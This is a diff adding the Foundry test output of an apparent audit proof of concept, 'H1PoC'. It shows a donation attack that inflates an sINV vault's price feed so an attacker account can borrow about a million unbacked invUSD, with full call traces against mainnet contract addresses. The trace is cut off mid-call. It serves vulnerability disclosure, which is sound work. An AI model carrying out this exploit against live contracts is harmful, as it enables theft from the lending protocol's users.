@@ -1,0 +1,728 @@
+No files changed, compilation skipped
+
+Ran 1 test for test/H1PoC.t.sol:H1PoC
+[PASS] test_H1_DonationInflatesFeedAndEnablesUnbackedBorrow() (gas: 2263811)
+Logs:
+  baseline totalAssets INV: 232724
+  baseline totalSupply sINV: 223412
+  baseline previewRedeem 1 sINV (INV wei): 1041679421095837157
+  baseline feed price (USD 1e18): 765262798
+  baseline lender price (USD 1e18): 765262798
+  attacker sINV shares: 187197
+  attacker fraction of sINV supply (bps): 4559
+  after donation totalAssets INV: 927724
+  after donation previewRedeem 1 sINV (INV wei): 2259377843114223804
+  after donation feed price (USD 1e18): 1659836775
+  borrowing power at inflated price (invUSD): 2019664
+  borrowing power at TRUE price (invUSD): 931160
+  invUSD actually borrowed: 1999468
+  attacker debt on lender: 1999468
+  UNBACKED invUSD borrowed (no true collateral): 1068307
+  freePsmAssets USDS (exit liquidity): 235157
+  invUSD Coin totalSupply: 2510495
+  getSellAmountOut(borrowed) USDS: 1999468
+  sold 100k invUSD -> USDS received: 99999
+
+Traces:
+  [2445011] H1PoC::test_H1_DonationInflatesFeedAndEnablesUnbackedBorrow()
+    ├─ [0] VM::addr(<pk>) [staticcall]
+    │   └─ ← [Return] attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e]
+    ├─ [0] VM::label(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], "attacker")
+    │   └─ ← [Return]
+    ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e]) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] VM::record()
+    │   └─ ← [Return]
+    ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e]) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] VM::accesses(0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68) [staticcall]
+    │   └─ ← [Return] [0x0000277d9451ae2e4917a9d09bf2881dfc37e1e4c6deb05a71e7a47a6ee27a26], []
+    ├─ [0] VM::stopRecord()
+    │   └─ ← [Return]
+    ├─ [0] VM::load(0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68, 0x0000277d9451ae2e4917a9d09bf2881dfc37e1e4c6deb05a71e7a47a6ee27a26) [staticcall]
+    │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000000
+    ├─ emit WARNING_UninitedSlot(who: 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68, slot: 272553720678757808504523957113500525041070900869188230201497084628204070 [2.725e71])
+    ├─ [0] VM::load(0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68, 0x0000277d9451ae2e4917a9d09bf2881dfc37e1e4c6deb05a71e7a47a6ee27a26) [staticcall]
+    │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000000
+    ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e]) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] VM::store(0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68, 0x0000277d9451ae2e4917a9d09bf2881dfc37e1e4c6deb05a71e7a47a6ee27a26, 0xffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff)
+    │   └─ ← [Return]
+    ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e]) [staticcall]
+    │   └─ ← [Return] 79228162514264337593543950335 [7.922e28]
+    ├─ [0] VM::store(0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68, 0x0000277d9451ae2e4917a9d09bf2881dfc37e1e4c6deb05a71e7a47a6ee27a26, 0x0000000000000000000000000000000000000000000000000000000000000000)
+    │   └─ ← [Return]
+    ├─ emit SlotFound(who: 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68, fsig: 0x70a08231, keysHash: 0x95e39942d3d4e3c52b847ed093f9085ab6d2d9a023036bf9d1450847eda30f16, slot: 272553720678757808504523957113500525041070900869188230201497084628204070 [2.725e71])
+    ├─ [0] VM::load(0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68, 0x0000277d9451ae2e4917a9d09bf2881dfc37e1e4c6deb05a71e7a47a6ee27a26) [staticcall]
+    │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000000
+    ├─ [0] VM::store(0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68, 0x0000277d9451ae2e4917a9d09bf2881dfc37e1e4c6deb05a71e7a47a6ee27a26, 0x00000000000000000000000000000000000000000000943b1377290cbd800000)
+    │   └─ ← [Return]
+    ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e]) [staticcall]
+    │   └─ ← [Return] 700000000000000000000000 [7e23]
+    ├─ [0] VM::deal(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], 10000000000000000000 [1e19])
+    │   └─ ← [Return]
+    ├─ [51161] 0x08d23468A467d2bb86FaE0e32F247A26C7E2e994::totalAssets() [staticcall]
+    │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x08d23468A467d2bb86FaE0e32F247A26C7E2e994) [staticcall]
+    │   │   └─ ← [Return] 0
+    │   ├─ [39127] 0x5d2062751a100B384215af7dbaCd49398d120943::balance() [staticcall]
+    │   │   ├─ [36461] 0x502a7759809bD673cd39A0055beed44b40EAac98::balance() [delegatecall]
+    │   │   │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x5d2062751a100B384215af7dbaCd49398d120943) [staticcall]
+    │   │   │   │   └─ ← [Return] 0
+    │   │   │   ├─ [2343] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::accrualBlockNumber() [staticcall]
+    │   │   │   │   └─ ← [Return] 0x000000000000000000000000000000000000000000000000000000000194be1c
+    │   │   │   ├─ [2388] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::rewardPerBlock() [staticcall]
+    │   │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000000
+    │   │   │   ├─ [2448] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::rewardTreasury() [staticcall]
+    │   │   │   │   └─ ← [Return] 0x000000000000000000000000926df14a23be491164dcf93f4c468a50ef659d5b
+    │   │   │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x926dF14a23BE491164dCF93f4c468A50ef659D5B) [staticcall]
+    │   │   │   │   └─ ← [Return] 2414190350602171975905 [2.414e21]
+    │   │   │   ├─ [448] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::rewardTreasury() [staticcall]
+    │   │   │   │   └─ ← [Return] 0x000000000000000000000000926df14a23be491164dcf93f4c468a50ef659d5b
+    │   │   │   ├─ [3239] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::allowance(0x926dF14a23BE491164dCF93f4c468A50ef659D5B, 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B) [staticcall]
+    │   │   │   │   └─ ← [Return] 26123076062373017996820 [2.612e22]
+    │   │   │   ├─ [2411] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::totalSupply() [staticcall]
+    │   │   │   │   └─ ← [Return] 63073520443645439109115 [6.307e22]
+    │   │   │   ├─ [5792] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::getCash() [staticcall]
+    │   │   │   │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B) [staticcall]
+    │   │   │   │   │   └─ ← [Return] 493818824232065908056870 [4.938e23]
+    │   │   │   │   └─ ← [Return] 0x000000000000000000000000000000000000000000006891f8dbb2cd0497a326
+    │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000031496094ac5dce1070fd
+    │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000031496094ac5dce1070fd
+    │   └─ ← [Return] 232724715028048345154397 [2.327e23]
+    ├─ [2396] 0x08d23468A467d2bb86FaE0e32F247A26C7E2e994::totalSupply() [staticcall]
+    │   └─ ← [Return] 223412990901964913712756 [2.234e23]
+    ├─ [53554] 0x08d23468A467d2bb86FaE0e32F247A26C7E2e994::previewRedeem(1000000000000000000 [1e18]) [staticcall]
+    │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x08d23468A467d2bb86FaE0e32F247A26C7E2e994) [staticcall]
+    │   │   └─ ← [Return] 0
+    │   ├─ [39127] 0x5d2062751a100B384215af7dbaCd49398d120943::balance() [staticcall]
+    │   │   ├─ [36461] 0x502a7759809bD673cd39A0055beed44b40EAac98::balance() [delegatecall]
+    │   │   │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x5d2062751a100B384215af7dbaCd49398d120943) [staticcall]
+    │   │   │   │   └─ ← [Return] 0
+    │   │   │   ├─ [2343] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::accrualBlockNumber() [staticcall]
+    │   │   │   │   └─ ← [Return] 0x000000000000000000000000000000000000000000000000000000000194be1c
+    │   │   │   ├─ [2388] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::rewardPerBlock() [staticcall]
+    │   │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000000
+    │   │   │   ├─ [2448] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::rewardTreasury() [staticcall]
+    │   │   │   │   └─ ← [Return] 0x000000000000000000000000926df14a23be491164dcf93f4c468a50ef659d5b
+    │   │   │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x926dF14a23BE491164dCF93f4c468A50ef659D5B) [staticcall]
+    │   │   │   │   └─ ← [Return] 2414190350602171975905 [2.414e21]
+    │   │   │   ├─ [448] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::rewardTreasury() [staticcall]
+    │   │   │   │   └─ ← [Return] 0x000000000000000000000000926df14a23be491164dcf93f4c468a50ef659d5b
+    │   │   │   ├─ [3239] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::allowance(0x926dF14a23BE491164dCF93f4c468A50ef659D5B, 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B) [staticcall]
+    │   │   │   │   └─ ← [Return] 26123076062373017996820 [2.612e22]
+    │   │   │   ├─ [2411] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::totalSupply() [staticcall]
+    │   │   │   │   └─ ← [Return] 63073520443645439109115 [6.307e22]
+    │   │   │   ├─ [5792] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::getCash() [staticcall]
+    │   │   │   │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B) [staticcall]
+    │   │   │   │   │   └─ ← [Return] 493818824232065908056870 [4.938e23]
+    │   │   │   │   └─ ← [Return] 0x000000000000000000000000000000000000000000006891f8dbb2cd0497a326
+    │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000031496094ac5dce1070fd
+    │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000031496094ac5dce1070fd
+    │   └─ ← [Return] 1041679421095837157 [1.041e18]
+    ├─ [125630] 0x5221571fb2C1EB20E905110fbAd3A274529f58af::latestRoundData() [staticcall]
+    │   ├─ [65345] 0xeca2f329A011a4d464F8ef97e493974964911ed0::latestRoundData() [staticcall]
+    │   │   ├─ [58634] 0x4C871E951228c2f7224416C921e742a86Ef8EECB::latestRoundData() [staticcall]
+    │   │   │   ├─ [24373] 0x22390B88C53D1631f673b8Dcd91860267137b2c8::latestRoundData() [staticcall]
+    │   │   │   │   ├─ [15642] 0x5f4eC3Df9cbd43714FE2740f5E3616155c5b8419::latestRoundData() [staticcall]
+    │   │   │   │   │   ├─ [7409] 0x7d4E742018fb52E48b08BE73d041C18B21de6Fb5::latestRoundData() [staticcall]
+    │   │   │   │   │   │   └─ ← [Return] 36564 [3.656e4], 166059143731 [1.66e11], 1796033943 [1.796e9], 1796033963 [1.796e9], 36564 [3.656e4]
+    │   │   │   │   │   └─ ← [Return] 129127208515966897876 [1.291e20], 166059143731 [1.66e11], 1796033943 [1.796e9], 1796033963 [1.796e9], 129127208515966897876 [1.291e20]
+    │   │   │   │   ├─ [371] 0x5f4eC3Df9cbd43714FE2740f5E3616155c5b8419::aggregator() [staticcall]
+    │   │   │   │   │   └─ ← [Return] 0x0000000000000000000000007d4e742018fb52e48b08be73d041c18b21de6fb5
+    │   │   │   │   ├─ [322] 0x7d4E742018fb52E48b08BE73d041C18B21de6Fb5::maxAnswer() [staticcall]
+    │   │   │   │   │   └─ ← [Return] 0x00000000000000000000ffffffffffffffffffffffffffffffffffffffffffff
+    │   │   │   │   ├─ [300] 0x7d4E742018fb52E48b08BE73d041C18B21de6Fb5::minAnswer() [staticcall]
+    │   │   │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │   │   └─ ← [Return] 129127208515966897876 [1.291e20], 1660591437310000000000 [1.66e21], 1796033943 [1.796e9], 1796033963 [1.796e9], 129127208515966897876 [1.291e20]
+    │   │   │   ├─ [9881] 0xDcD90D866Ff9636e5a04768825d05d27b3Fb19eC::fee() [staticcall]
+    │   │   │   │   └─ ← [Return] 0x000000000000000000000000000000000000000000000000000000000503b50d
+    │   │   │   ├─ [14921] 0xDcD90D866Ff9636e5a04768825d05d27b3Fb19eC::price_oracle() [staticcall]
+    │   │   │   │   ├─ [718] 0x1Fd8Af16DC4BEBd950521308D55d0543b6cDF4A1::wad_exp(-12692840646651270207 [-1.269e19]) [staticcall]
+    │   │   │   │   │   └─ ← [Return] 0x000000000000000000000000000000000000000000000000000002cb7fef9a7d
+    │   │   │   │   └─ ← [Return] 0x000000000000000000000000000000000000000000000000000fd9ba9a4f9705
+    │   │   │   └─ ← [Return] 129127208515966897876 [1.291e20], 7346432917553323578 [7.346e18], 1796033943 [1.796e9], 1796033963 [1.796e9], 129127208515966897876 [1.291e20]
+    │   │   └─ ← [Return] 129127208515966897876 [1.291e20], 7346432917553323578 [7.346e18], 1796033943 [1.796e9], 1796033963 [1.796e9], 129127208515966897876 [1.291e20]
+    │   ├─ [53554] 0x08d23468A467d2bb86FaE0e32F247A26C7E2e994::previewRedeem(1000000000000000000 [1e18]) [staticcall]
+    │   │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x08d23468A467d2bb86FaE0e32F247A26C7E2e994) [staticcall]
+    │   │   │   └─ ← [Return] 0
+    │   │   ├─ [39127] 0x5d2062751a100B384215af7dbaCd49398d120943::balance() [staticcall]
+    │   │   │   ├─ [36461] 0x502a7759809bD673cd39A0055beed44b40EAac98::balance() [delegatecall]
+    │   │   │   │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x5d2062751a100B384215af7dbaCd49398d120943) [staticcall]
+    │   │   │   │   │   └─ ← [Return] 0
+    │   │   │   │   ├─ [2343] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::accrualBlockNumber() [staticcall]
+    │   │   │   │   │   └─ ← [Return] 0x000000000000000000000000000000000000000000000000000000000194be1c
+    │   │   │   │   ├─ [2388] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::rewardPerBlock() [staticcall]
+    │   │   │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000000
+    │   │   │   │   ├─ [2448] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::rewardTreasury() [staticcall]
+    │   │   │   │   │   └─ ← [Return] 0x000000000000000000000000926df14a23be491164dcf93f4c468a50ef659d5b
+    │   │   │   │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x926dF14a23BE491164dCF93f4c468A50ef659D5B) [staticcall]
+    │   │   │   │   │   └─ ← [Return] 2414190350602171975905 [2.414e21]
+    │   │   │   │   ├─ [448] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::rewardTreasury() [staticcall]
+    │   │   │   │   │   └─ ← [Return] 0x000000000000000000000000926df14a23be491164dcf93f4c468a50ef659d5b
+    │   │   │   │   ├─ [3239] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::allowance(0x926dF14a23BE491164dCF93f4c468A50ef659D5B, 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B) [staticcall]
+    │   │   │   │   │   └─ ← [Return] 26123076062373017996820 [2.612e22]
+    │   │   │   │   ├─ [2411] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::totalSupply() [staticcall]
+    │   │   │   │   │   └─ ← [Return] 63073520443645439109115 [6.307e22]
+    │   │   │   │   ├─ [5792] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::getCash() [staticcall]
+    │   │   │   │   │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B) [staticcall]
+    │   │   │   │   │   │   └─ ← [Return] 493818824232065908056870 [4.938e23]
+    │   │   │   │   │   └─ ← [Return] 0x000000000000000000000000000000000000000000006891f8dbb2cd0497a326
+    │   │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000031496094ac5dce1070fd
+    │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000031496094ac5dce1070fd
+    │   │   └─ ← [Return] 1041679421095837157 [1.041e18]
+    │   └─ ← [Return] 129127208515966897876 [1.291e20], 7652627988676348086 [7.652e18], 1796033943 [1.796e9], 1796033963 [1.796e9], 129127208515966897876 [1.291e20]
+    ├─ [142525] 0xf8B349dA9244253288f6853835e6582955FD49c9::getCollateralPrice() [staticcall]
+    │   ├─ [130311] 0xf8B349dA9244253288f6853835e6582955FD49c9::getFeedPrice() [staticcall]
+    │   │   ├─ [125630] 0x5221571fb2C1EB20E905110fbAd3A274529f58af::latestRoundData() [staticcall]
+    │   │   │   ├─ [65345] 0xeca2f329A011a4d464F8ef97e493974964911ed0::latestRoundData() [staticcall]
+    │   │   │   │   ├─ [58634] 0x4C871E951228c2f7224416C921e742a86Ef8EECB::latestRoundData() [staticcall]
+    │   │   │   │   │   ├─ [24373] 0x22390B88C53D1631f673b8Dcd91860267137b2c8::latestRoundData() [staticcall]
+    │   │   │   │   │   │   ├─ [15642] 0x5f4eC3Df9cbd43714FE2740f5E3616155c5b8419::latestRoundData() [staticcall]
+    │   │   │   │   │   │   │   ├─ [7409] 0x7d4E742018fb52E48b08BE73d041C18B21de6Fb5::latestRoundData() [staticcall]
+    │   │   │   │   │   │   │   │   └─ ← [Return] 36564 [3.656e4], 166059143731 [1.66e11], 1796033943 [1.796e9], 1796033963 [1.796e9], 36564 [3.656e4]
+    │   │   │   │   │   │   │   └─ ← [Return] 129127208515966897876 [1.291e20], 166059143731 [1.66e11], 1796033943 [1.796e9], 1796033963 [1.796e9], 129127208515966897876 [1.291e20]
+    │   │   │   │   │   │   ├─ [371] 0x5f4eC3Df9cbd43714FE2740f5E3616155c5b8419::aggregator() [staticcall]
+    │   │   │   │   │   │   │   └─ ← [Return] 0x0000000000000000000000007d4e742018fb52e48b08be73d041c18b21de6fb5
+    │   │   │   │   │   │   ├─ [322] 0x7d4E742018fb52E48b08BE73d041C18B21de6Fb5::maxAnswer() [staticcall]
+    │   │   │   │   │   │   │   └─ ← [Return] 0x00000000000000000000ffffffffffffffffffffffffffffffffffffffffffff
+    │   │   │   │   │   │   ├─ [300] 0x7d4E742018fb52E48b08BE73d041C18B21de6Fb5::minAnswer() [staticcall]
+    │   │   │   │   │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │   │   │   │   └─ ← [Return] 129127208515966897876 [1.291e20], 1660591437310000000000 [1.66e21], 1796033943 [1.796e9], 1796033963 [1.796e9], 129127208515966897876 [1.291e20]
+    │   │   │   │   │   ├─ [9881] 0xDcD90D866Ff9636e5a04768825d05d27b3Fb19eC::fee() [staticcall]
+    │   │   │   │   │   │   └─ ← [Return] 0x000000000000000000000000000000000000000000000000000000000503b50d
+    │   │   │   │   │   ├─ [14921] 0xDcD90D866Ff9636e5a04768825d05d27b3Fb19eC::price_oracle() [staticcall]
+    │   │   │   │   │   │   ├─ [718] 0x1Fd8Af16DC4BEBd950521308D55d0543b6cDF4A1::wad_exp(-12692840646651270207 [-1.269e19]) [staticcall]
+    │   │   │   │   │   │   │   └─ ← [Return] 0x000000000000000000000000000000000000000000000000000002cb7fef9a7d
+    │   │   │   │   │   │   └─ ← [Return] 0x000000000000000000000000000000000000000000000000000fd9ba9a4f9705
+    │   │   │   │   │   └─ ← [Return] 129127208515966897876 [1.291e20], 7346432917553323578 [7.346e18], 1796033943 [1.796e9], 1796033963 [1.796e9], 129127208515966897876 [1.291e20]
+    │   │   │   │   └─ ← [Return] 129127208515966897876 [1.291e20], 7346432917553323578 [7.346e18], 1796033943 [1.796e9], 1796033963 [1.796e9], 129127208515966897876 [1.291e20]
+    │   │   │   ├─ [53554] 0x08d23468A467d2bb86FaE0e32F247A26C7E2e994::previewRedeem(1000000000000000000 [1e18]) [staticcall]
+    │   │   │   │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x08d23468A467d2bb86FaE0e32F247A26C7E2e994) [staticcall]
+    │   │   │   │   │   └─ ← [Return] 0
+    │   │   │   │   ├─ [39127] 0x5d2062751a100B384215af7dbaCd49398d120943::balance() [staticcall]
+    │   │   │   │   │   ├─ [36461] 0x502a7759809bD673cd39A0055beed44b40EAac98::balance() [delegatecall]
+    │   │   │   │   │   │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x5d2062751a100B384215af7dbaCd49398d120943) [staticcall]
+    │   │   │   │   │   │   │   └─ ← [Return] 0
+    │   │   │   │   │   │   ├─ [2343] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::accrualBlockNumber() [staticcall]
+    │   │   │   │   │   │   │   └─ ← [Return] 0x000000000000000000000000000000000000000000000000000000000194be1c
+    │   │   │   │   │   │   ├─ [2388] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::rewardPerBlock() [staticcall]
+    │   │   │   │   │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000000
+    │   │   │   │   │   │   ├─ [2448] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::rewardTreasury() [staticcall]
+    │   │   │   │   │   │   │   └─ ← [Return] 0x000000000000000000000000926df14a23be491164dcf93f4c468a50ef659d5b
+    │   │   │   │   │   │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x926dF14a23BE491164dCF93f4c468A50ef659D5B) [staticcall]
+    │   │   │   │   │   │   │   └─ ← [Return] 2414190350602171975905 [2.414e21]
+    │   │   │   │   │   │   ├─ [448] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::rewardTreasury() [staticcall]
+    │   │   │   │   │   │   │   └─ ← [Return] 0x000000000000000000000000926df14a23be491164dcf93f4c468a50ef659d5b
+    │   │   │   │   │   │   ├─ [3239] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::allowance(0x926dF14a23BE491164dCF93f4c468A50ef659D5B, 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B) [staticcall]
+    │   │   │   │   │   │   │   └─ ← [Return] 26123076062373017996820 [2.612e22]
+    │   │   │   │   │   │   ├─ [2411] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::totalSupply() [staticcall]
+    │   │   │   │   │   │   │   └─ ← [Return] 63073520443645439109115 [6.307e22]
+    │   │   │   │   │   │   ├─ [5792] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::getCash() [staticcall]
+    │   │   │   │   │   │   │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B) [staticcall]
+    │   │   │   │   │   │   │   │   └─ ← [Return] 493818824232065908056870 [4.938e23]
+    │   │   │   │   │   │   │   └─ ← [Return] 0x000000000000000000000000000000000000000000006891f8dbb2cd0497a326
+    │   │   │   │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000031496094ac5dce1070fd
+    │   │   │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000031496094ac5dce1070fd
+    │   │   │   │   └─ ← [Return] 1041679421095837157 [1.041e18]
+    │   │   │   └─ ← [Return] 129127208515966897876 [1.291e20], 7652627988676348086 [7.652e18], 1796033943 [1.796e9], 1796033963 [1.796e9], 129127208515966897876 [1.291e20]
+    │   │   ├─ [166] 0x5221571fb2C1EB20E905110fbAd3A274529f58af::decimals() [staticcall]
+    │   │   │   └─ ← [Return] 18
+    │   │   └─ ← [Return] 7652627988676348086 [7.652e18], 1796033963 [1.796e9]
+    │   ├─ [2572] 0x08d23468A467d2bb86FaE0e32F247A26C7E2e994::balanceOf(0xf8B349dA9244253288f6853835e6582955FD49c9) [staticcall]
+    │   │   └─ ← [Return] 106203866529545160323534 [1.062e23]
+    │   └─ ← [Return] 7652627988676348086 [7.652e18], false, true
+    ├─ emit log_named_uint(key: "baseline totalAssets INV", val: 232724 [2.327e5])
+    ├─ emit log_named_uint(key: "baseline totalSupply sINV", val: 223412 [2.234e5])
+    ├─ emit log_named_uint(key: "baseline previewRedeem 1 sINV (INV wei)", val: 1041679421095837157 [1.041e18])
+    ├─ emit log_named_uint(key: "baseline feed price (USD 1e18)", val: 765262798 [7.652e8])
+    ├─ emit log_named_uint(key: "baseline lender price (USD 1e18)", val: 765262798 [7.652e8])
+    ├─ [0] VM::startPrank(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e])
+    │   └─ ← [Return]
+    ├─ [47084] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::approve(0x08d23468A467d2bb86FaE0e32F247A26C7E2e994, 195000000000000000000000 [1.95e23])
+    │   ├─ emit Approval(owner: attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], spender: 0x08d23468A467d2bb86FaE0e32F247A26C7E2e994, amount: 195000000000000000000000 [1.95e23])
+    │   └─ ← [Return] true
+    ├─ [364926] 0x08d23468A467d2bb86FaE0e32F247A26C7E2e994::deposit(195000000000000000000000 [1.95e23], attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e])
+    │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x08d23468A467d2bb86FaE0e32F247A26C7E2e994) [staticcall]
+    │   │   └─ ← [Return] 0
+    │   ├─ [39127] 0x5d2062751a100B384215af7dbaCd49398d120943::balance() [staticcall]
+    │   │   ├─ [36461] 0x502a7759809bD673cd39A0055beed44b40EAac98::balance() [delegatecall]
+    │   │   │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x5d2062751a100B384215af7dbaCd49398d120943) [staticcall]
+    │   │   │   │   └─ ← [Return] 0
+    │   │   │   ├─ [2343] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::accrualBlockNumber() [staticcall]
+    │   │   │   │   └─ ← [Return] 0x000000000000000000000000000000000000000000000000000000000194be1c
+    │   │   │   ├─ [2388] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::rewardPerBlock() [staticcall]
+    │   │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000000
+    │   │   │   ├─ [2448] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::rewardTreasury() [staticcall]
+    │   │   │   │   └─ ← [Return] 0x000000000000000000000000926df14a23be491164dcf93f4c468a50ef659d5b
+    │   │   │   ├─ [2972] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::balanceOf(0x926dF14a23BE491164dCF93f4c468A50ef659D5B) [staticcall]
+    │   │   │   │   └─ ← [Return] 2414190350602171975905 [2.414e21]
+    │   │   │   ├─ [448] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::rewardTreasury() [staticcall]
+    │   │   │   │   └─ ← [Return] 0x000000000000000000000000926df14a23be491164dcf93f4c468a50ef659d5b
+    │   │   │   ├─ [3239] 0x41D5D79431A913C4aE7d69a668ecdfE5fF9DFB68::allowance(0x926dF14a23BE491164dCF93f4c468A50ef659D5B, 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B) [staticcall]
+    │   │   │   │   └─ ← [Return] 26123076062373017996820 [2.612e22]
+    │   │   │   ├─ [2411] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::totalSupply() [staticcall]
+    │   │   │   │   └─ ← [Return] 63073520443645439109115 [6.307e22]
+    │   │   │   ├─ [5792] 0x1637e4e9941D55703a7A5E7807d6aDA3f7DCD61B::getCash() [staticcall]
